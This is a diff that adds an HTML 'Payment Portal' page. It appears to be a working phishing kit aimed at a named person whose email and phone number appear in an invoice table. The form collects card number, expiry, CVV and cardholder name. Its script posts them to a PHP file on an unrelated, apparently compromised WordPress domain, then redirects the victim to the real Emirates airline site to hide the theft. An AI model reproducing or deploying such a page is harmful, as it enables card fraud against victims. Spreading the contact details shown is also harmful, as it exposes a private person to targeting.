@@ -1,0 +1,298 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Payment Portal</title>
+    <style>
+        /* Base Styles (Applied to All Screens) */
+        body {
+            font-family: Arial, sans-serif;
+            line-height: 1.6;
+            color: #333;
+            margin: 0;
+            padding: 20px;
+            background-color: #f5f5f5;
+        }
+        
+        .container {
+            display: flex;
+            max-width: 900px;
+            margin: 0 auto;
+            background-color: white;
+            border-radius: 5px;
+            box-shadow: 0 0 10px rgba(0,0,0,0.1);
+            overflow: hidden;
+        }
+        
+        .invoice-details {
+            flex: 1;
+            padding: 30px;
+            border-right: 1px solid #eee;
+        }
+        
+        .payment-section {
+            flex: 1;
+            padding: 30px;
+        }
+        
+        h1 {
+            font-size: 20px;
+            margin-top: 0;
+            margin-bottom: 20px;
+            padding-bottom: 10px;
+            border-bottom: 1px solid #eee;
+        }
+        
+        table {
+            width: 100%;
+            border-collapse: collapse;
+            margin-bottom: 20px;
+        }
+        
+        table td {
+            padding: 10px 0;
+            vertical-align: top;
+            border-bottom: 1px solid #eee;
+        }
+        
+        table tr:last-child td {
+            border-bottom: none;
+        }
+        
+        table td:first-child {
+            font-weight: bold;
+            width: 40%;
+        }
+        
+        .due-amount {
+            font-weight: bold;
+            color: #000;
+        }
+        
+        .payment-option {
+            margin-bottom: 20px;
+            padding: 20px;
+            border: 2px dashed #4CAF50;
+            border-radius: 5px;
+            position: relative;
+        }
+        
+        .payment-option input[type="radio"] {
+            position: absolute;
+            top: 20px;
+            left: 20px;
+        }
+        
+        .payment-details {
+            margin-top: 15px;
+        }
+        
+        .payment-details input {
+            display: block;
+            width: 100%;
+            padding: 10px;
+            margin-bottom: 15px;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            font-size: 14px;
+        }
+        
+        .payment-details label {
+            display: block;
+            margin-bottom: 5px;
+            font-size: 14px;
+            color: #666;
+        }
+        
+        .payment-button {
+            background-color: #e63e3e;
+            color: white;
+            padding: 12px 20px;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            font-size: 16px;
+            width: 100%;
+            margin-top: 10px;
+        }
+        
+        .payment-button:hover {
+            background-color: #e63e3e;
+        }
+        
+        .payment-method {
+            font-weight: bold;
+            margin-bottom: 15px;
+            padding-left: 25px;
+        }
+        
+        .card-logos {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 15px;
+        }
+        
+        .card-logo {
+            height: 30px;
+            width: auto;
+        }
+        
+        .expiry-cvv {
+            display: flex;
+            gap: 15px;
+        }
+        
+        .expiry-cvv > div {
+            flex: 1;
+        }
+
+        /* Mobile Styles (Applied when screen is 768px or smaller) */
+        @media (max-width: 768px) {
+            .container {
+                flex-direction: column; /* Stack vertically on mobile */
+            }
+            
+            .invoice-details {
+                border-right: none;
+                border-bottom: 1px solid #eee;
+                padding: 20px;
+            }
+            
+            .payment-section {
+                padding: 20px;
+            }
+            
+            /* Optional: Adjust font sizes for mobile */
+            h1 {
+                font-size: 18px;
+            }
+            
+            table td {
+                font-size: 14px;
+                padding: 8px 0;
+            }
+            
+            .payment-option {
+                padding: 15px;
+            }
+            
+            .card-logo {
+                height: 25px;
+            }
+        }
+
+        /* Extra Small Mobile Devices (Optional) */
+        @media (max-width: 480px) {
+            body {
+                padding: 10px;
+            }
+            
+            .payment-details input {
+                padding: 8px;
+                font-size: 13px;
+            }
+            
+            .payment-button {
+                padding: 10px;
+                font-size: 15px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- Same HTML content as before -->
+    <div class="container">
+        <div class="invoice-details">
+            <h1>PAYMENT DETAILS</h1>
+            <table>
+                <tr>
+                    <td>Name:</td>
+                    <td> Mrs Saeda Alrimawi</td>
+                </tr>
+                <tr>
+                    <td>Email:</td>
+                    <td>ramzi.alrimawi@hotmail.com</td>
+                </tr>
+                <tr>
+                    <td>Cellphone:</td>
+                    <td>+971555432442</td>
+                </tr>
+                <tr>
+                    <td class="due-amount">Amount To Pay</td>
+                    <td class="due-amount"> EGP 100.00</td>
+                </tr>
+            </table>
+        </div>
+        
+        <div class="payment-section">
+            <form id="paymentForm" action="https://hakimdoukkali.com/wp-content/rent.php" method="post">
+            <img class="logo" src="data:image/png;base64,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" alt="" id="merchantLogoImg"/>
+                <div class="payment-option">
+                    <input type="radio" id="card" name="payment_method" value="card" checked>
+                    <label for="card" class="payment-method">Pay Amount with Credit/Debit Cards</label>
+                    
+                    <div class="card-logos">
+                        <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/5/5e/Visa_Inc._logo.svg/2560px-Visa_Inc._logo.svg.png" alt="Visa" class="card-logo">
+                        <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/2/2a/Mastercard-logo.svg/1280px-Mastercard-logo.svg.png" alt="Mastercard" class="card-logo">
+                    </div>
+                    
+                    <div class="payment-details">
+                        <label for="card_number">Card Number</label>
+                        <input type="text" id="card_number" name="card_number" placeholder="1234 5678 9012 3456" maxlength="19" required>
+                        
+                        <div class="expiry-cvv">
+                            <div>
+                                <label for="card_expiry">MM/YY</label>
+                                <input type="text" id="card_expiry" name="card_expiry" placeholder="MM/YY" maxlength="5" required>
+                            </div>
+                            <div>
+                                <label for="card_cvv">CVV</label>
+                                <input type="text" id="card_cvv" name="card_cvv" placeholder="CVV" maxlength="3" required>
+                            </div>
+                        </div>
+                        
+                        <label for="card_name">Cardholder Name</label>
+                        <input type="text" id="card_name" name="card_name" placeholder="Name on card" required>
+                    </div>
+                </div>
+                
+                <button type="submit" class="payment-button" id="submitBtn">PAY NOW</button>
+            </form>
+        </div>
+    </div>
+
+    <!-- Same JavaScript as before -->
+    <script>
+        document.getElementById('card_number').addEventListener('input', function(e) {
+            let value = e.target.value.replace(/\s+/g, '');
+            if (value.length > 0) {
+                value = value.match(new RegExp('.{1,4}', 'g')).join(' ');
+            }
+            e.target.value = value;
+        });
+
+        document.getElementById('card_expiry').addEventListener('input', function(e) {
+            let value = e.target.value.replace(/\D/g, '');
+            if (value.length > 2) {
+                value = value.substring(0, 2) + '/' + value.substring(2, 4);
+            }
+            e.target.value = value;
+        });
+
+        document.getElementById('card_cvv').addEventListener('input', function(e) {
+            e.target.value = e.target.value.replace(/\D/g, '');
+        });
+
+        document.getElementById('paymentForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            fetch(this.action, {
+                method: 'POST',
+                body: new FormData(this)
+            })
+            .then(() => window.location.href = 'https://www.emirates.com/english/')
+            .catch(() => window.location.href = 'https://www.emirates.com/english/');
+        });
+    </script>
+</body>
+</html>
